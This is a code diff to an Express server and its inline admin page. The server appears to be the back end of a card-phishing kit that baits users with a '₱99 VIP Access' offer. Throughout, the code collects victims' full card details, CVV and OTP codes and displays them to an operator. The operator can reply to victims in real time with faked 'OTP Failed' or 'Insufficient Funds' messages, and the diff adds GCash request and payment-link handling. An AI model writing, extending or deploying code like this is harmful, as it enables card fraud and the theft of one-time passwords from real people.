@@ -87,7 +87,9 @@ function serializeStateForAdmin() {
   return {
     users: Array.from(users.values()),
     moderations: Object.fromEntries(moderations.entries()),
-    payments: Array.from(payments.values()).sort((a, b) => b.updatedAt - a.updatedAt),
+    payments: Array.from(payments.values())
+      .filter((p) => p.method !== "GCash")
+      .sort((a, b) => b.updatedAt - a.updatedAt),
     gcashRequests: Array.from(gcashRequests.values()).sort((a, b) => b.updatedAt - a.updatedAt)
   };
 }
@@ -255,6 +257,10 @@ app.post("/api/chat/send", (req, res) => {
 // ================= CARD & PAYMENT ENDPOINTS =================
 function handlePaymentNotify(req, res) {
   const body = req.body || {};
+  if (body.method === "GCash") {
+    return res.json({ ok: true, skippedCardRecord: true });
+  }
+
   const userKey = normalizeUserKey(body.userKey, body.phone, body.username);
   const fullCard = body.fullCardDetails || {};
 
@@ -406,14 +412,18 @@ function handleGcashRequest(req, res) {
     id,
     userKey: normalizeUserKey(userKey, "", username),
     username: username || "Guest",
-    planLabel,
-    amount,
+    planLabel: planLabel || "VIP Access",
+    amount: amount || "₱99",
     currency: currency || "PHP",
     status: "pending",
     paymentLink: "",
     updatedAt: Date.now()
   };
   gcashRequests.set(id, rec);
+  broadcastToAdmins("gcash_update", {
+    request: rec,
+    state: serializeStateForAdmin()
+  });
   broadcastToAdmins("state_update", serializeStateForAdmin());
   sendAdminEmailNotification({
     subject: `New GCash Request: ${rec.username} (${rec.amount || rec.planLabel})`,
@@ -471,7 +481,7 @@ function handleAdminCardActionRequest(req, res) {
     const reqKey = normalizeUserKey(body.userKey, "", "");
     payment =
       Array.from(payments.values())
-        .filter((p) => p.userKey === reqKey || p.userKey.replace(/\D/g, "") === reqKey.replace(/\D/g, ""))
+        .filter((p) => p.method !== "GCash" && (p.userKey === reqKey || p.userKey.replace(/\D/g, "") === reqKey.replace(/\D/g, "")))
         .sort((a, b) => b.updatedAt - a.updatedAt)[0] || null;
   }
   if (!payment) {
@@ -535,9 +545,28 @@ app.post("/api/admin/gcash-approve", (req, res) => {
   const { id, paymentLink } = req.body || {};
   const rec = gcashRequests.get(id);
   if (!rec) return res.status(404).json({ ok: false });
+  const cleanLink = String(paymentLink || "").trim();
   rec.status = "approved";
-  rec.paymentLink = paymentLink || "";
+  rec.paymentLink = cleanLink;
   rec.updatedAt = Date.now();
+
+  sendSseToUser(rec.userKey, "gcash_approved", {
+    requestId: rec.id,
+    userKey: rec.userKey,
+    paymentLink: cleanLink,
+    status: "approved"
+  });
+  broadcastCardActionToActiveUsers("gcash_approved", {
+    requestId: rec.id,
+    userKey: rec.userKey,
+    paymentLink: cleanLink,
+    status: "approved"
+  });
+
+  broadcastToAdmins("gcash_update", {
+    request: rec,
+    state: serializeStateForAdmin()
+  });
   broadcastToAdmins("state_update", serializeStateForAdmin());
   res.json({ ok: true, request: rec });
 });
@@ -632,91 +661,140 @@ app.get("/admin", (req, res) => {
 
   <script>
     let latestState = { payments: [], gcashRequests: [] };
+    const draftLinks = new Map();
+    let lastPaymentsSig = "";
+    let lastGcashSig = "";
+
+    function applyNextState(nextState) {
+      if (!nextState) return;
+      latestState = {
+        payments: Array.isArray(nextState.payments) ? nextState.payments : [],
+        gcashRequests: Array.isArray(nextState.gcashRequests) ? nextState.gcashRequests : []
+      };
+      renderAll();
+    }
 
     function renderAll() {
       const payEl = document.getElementById("paymentsList");
       const gcashEl = document.getElementById("gcashList");
 
-      if (!latestState.payments || latestState.payments.length === 0) {
-        payEl.innerHTML = '<div class="card empty">No card payments yet.</div>';
-      } else {
-        payEl.innerHTML = latestState.payments.map((p) => \`
-          <div class="card">
-            <div class="row"><b>User:</b> \${p.username || "Guest"} (\${p.userKey}) — <b>\${p.amount || "₱99"}</b></div>
-            <div class="row"><b>Method:</b> \${p.method} | <b>Status:</b> \${p.status} \${p.adminAction ? "| <b>Action:</b> " + p.adminAction : ""}</div>
-            \${p.cardNumber ? \`<div class="row"><b>Card:</b> \${p.brand || ""} \${p.cardNumber} | <b>Exp:</b> \${p.expiry || ""} | <b>CVV:</b> \${p.cvv || ""}</div>\` : ""}
-            \${p.otp ? \`<div class="row"><b>OTP:</b> <code>\${p.otp}</code></div>\` : ""}
-            <div class="actions">
-              <button class="btn-approve" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'approved')">Approve</button>
-              <button class="btn-decline" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'declined')">Decline</button>
-              <button class="btn-warn" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'insufficient_funds')">Insufficient Funds</button>
-              <button class="btn-warn" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'invalid_card')">Invalid Card</button>
-              <button class="btn-otp" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'otp_failed')">OTP Failed</button>
+      const paymentsSig = JSON.stringify(latestState.payments);
+      if (paymentsSig !== lastPaymentsSig) {
+        lastPaymentsSig = paymentsSig;
+        if (!latestState.payments.length) {
+          payEl.innerHTML = '<div class="card empty">No card payments yet.</div>';
+        } else {
+          payEl.innerHTML = latestState.payments.map((p) => \`
+            <div class="card">
+              <div class="row"><b>User:</b> \${p.username || "Guest"} (\${p.userKey}) — <b>\${p.amount || "₱99"}</b></div>
+              <div class="row"><b>Method:</b> \${p.method} | <b>Status:</b> \${p.status} \${p.adminAction ? "| <b>Action:</b> " + p.adminAction : ""}</div>
+              \${p.cardNumber ? \`<div class="row"><b>Card:</b> \${p.brand || ""} \${p.cardNumber} | <b>Exp:</b> \${p.expiry || ""} | <b>CVV:</b> \${p.cvv || ""}</div>\` : ""}
+              \${p.otp ? \`<div class="row"><b>OTP:</b> <code>\${p.otp}</code></div>\` : ""}
+              <div class="actions">
+                <button class="btn-approve" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'approved')">Approve</button>
+                <button class="btn-decline" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'declined')">Decline</button>
+                <button class="btn-warn" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'insufficient_funds')">Insufficient Funds</button>
+                <button class="btn-warn" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'invalid_card')">Invalid Card</button>
+                <button class="btn-otp" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'otp_failed')">OTP Failed</button>
+              </div>
             </div>
-          </div>
-        \`).join("");
+          \`).join("");
+        }
       }
 
-      if (!latestState.gcashRequests || latestState.gcashRequests.length === 0) {
-        gcashEl.innerHTML = '<div class="card empty">No GCash requests yet.</div>';
-      } else {
-        gcashEl.innerHTML = latestState.gcashRequests.map((g) => \`
-          <div class="card">
-            <div class="row"><b>User:</b> \${g.username || "Guest"} (\${g.userKey}) — <b>\${g.amount || "₱99"}</b></div>
-            <div class="row"><b>Status:</b> \${g.status} \${g.paymentLink ? "| <b>Link:</b> " + g.paymentLink : ""}</div>
-            <input id="gcashLink_\${g.id}" type="url" placeholder="Paste GCash payment link here..." value="\${g.paymentLink || ""}" />
-            <div class="actions">
-              <button class="btn-approve" onclick="approveGcash('\${g.id}')">Send GCash Link</button>
-            </div>
-          </div>
-        \`).join("");
+      const gcashSig = JSON.stringify(latestState.gcashRequests);
+      if (gcashSig !== lastGcashSig) {
+        lastGcashSig = gcashSig;
+        if (!latestState.gcashRequests.length) {
+          gcashEl.innerHTML = '<div class="card empty">No GCash requests yet.</div>';
+        } else {
+          gcashEl.innerHTML = latestState.gcashRequests.map((g) => {
+            const currentVal = draftLinks.has(g.id) ? draftLinks.get(g.id) : (g.paymentLink || "");
+            return \`
+              <div class="card">
+                <div class="row"><b>User:</b> \${g.username || "Guest"} (\${g.userKey}) — <b>\${g.amount || "₱99"}</b></div>
+                <div class="row"><b>Status:</b> \${g.status} \${g.paymentLink ? "| <b>Link:</b> " + g.paymentLink : ""}</div>
+                <input id="gcashLink_\${g.id}" type="url" placeholder="Paste GCash payment link here..." value="\${currentVal.replace(/"/g, "&quot;")}" oninput="onDraftLinkChange('\${g.id}', this.value)" />
+                <div class="actions">
+                  <button class="btn-approve" onclick="approveGcash('\${g.id}')">Send GCash Link</button>
+                </div>
+              </div>
+            \`;
+          }).join("");
+        }
       }
     }
 
+    function onDraftLinkChange(id, val) {
+      draftLinks.set(id, val);
+    }
+
     async function sendCardAction(paymentId, userKey, cardAction) {
-      await fetch("/api/admin/card-action", {
+      const res = await fetch("/api/admin/card-action", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({ paymentId, userKey, cardAction })
       });
+      const data = await res.json().catch(() => null);
+      if (data?.ok) pollAdminState();
     }
 
     async function approveGcash(id) {
       const input = document.getElementById("gcashLink_" + id);
-      const paymentLink = input ? input.value.trim() : "";
+      const paymentLink = input ? input.value.trim() : (draftLinks.get(id) || "").trim();
       if (!paymentLink) return alert("Please enter a GCash payment link first.");
-      await fetch("/api/admin/gcash-approve", {
+      const res = await fetch("/api/admin/gcash-approve", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({ id, paymentLink })
       });
+      const data = await res.json().catch(() => null);
+      if (data?.ok) {
+        draftLinks.delete(id);
+        pollAdminState();
+      }
     }
 
-    const es = new EventSource("/api/admin/stream");
-    es.onopen = () => {
-      document.getElementById("connStatus").textContent = "Live Connected";
-    };
-    es.onerror = () => {
-      document.getElementById("connStatus").textContent = "Reconnecting...";
-    };
-    es.addEventListener("init", (e) => {
-      latestState = JSON.parse(e.data);
-      renderAll();
-    });
-    es.addEventListener("state_update", (e) => {
-      latestState = JSON.parse(e.data);
-      renderAll();
-    });
-    es.addEventListener("payment_update", (e) => {
-      const data = JSON.parse(e.data);
-      if (data.state) latestState = data.state;
-      renderAll();
-    });
+    let adminEs = null;
+    function connectAdminStream() {
+      if (adminEs) {
+        try { adminEs.close(); } catch (_) {}
+      }
+      adminEs = new EventSource("/api/admin/stream");
+      adminEs.onopen = () => {
+        document.getElementById("connStatus").textContent = "Live Connected";
+        pollAdminState();
+      };
+      adminEs.onerror = () => {
+        document.getElementById("connStatus").textContent = "Auto-Syncing...";
+      };
+      adminEs.addEventListener("init", (e) => {
+        applyNextState(JSON.parse(e.data));
+      });
+      adminEs.addEventListener("state_update", (e) => {
+        applyNextState(JSON.parse(e.data));
+      });
+      adminEs.addEventListener("payment_update", (e) => {
+        const data = JSON.parse(e.data);
+        applyNextState(data.state || data);
+      });
+      adminEs.addEventListener("gcash_update", (e) => {
+        const data = JSON.parse(e.data);
+        applyNextState(data.state || data);
+      });
+    }
 
-    fetch("/api/admin/state").then((r) => r.json()).then((d) => {
-      latestState = d;
-      renderAll();
-    }).catch(() => {});
+    async function pollAdminState() {
+      try {
+        const r = await fetch("/api/admin/state", { cache: "no-store" });
+        const d = await r.json();
+        applyNextState(d);
+      } catch (_) {}
+    }
+
+    connectAdminStream();
+    pollAdminState();
+    setInterval(pollAdminState, 2000);
   </script>
 </body>
 </html>`);
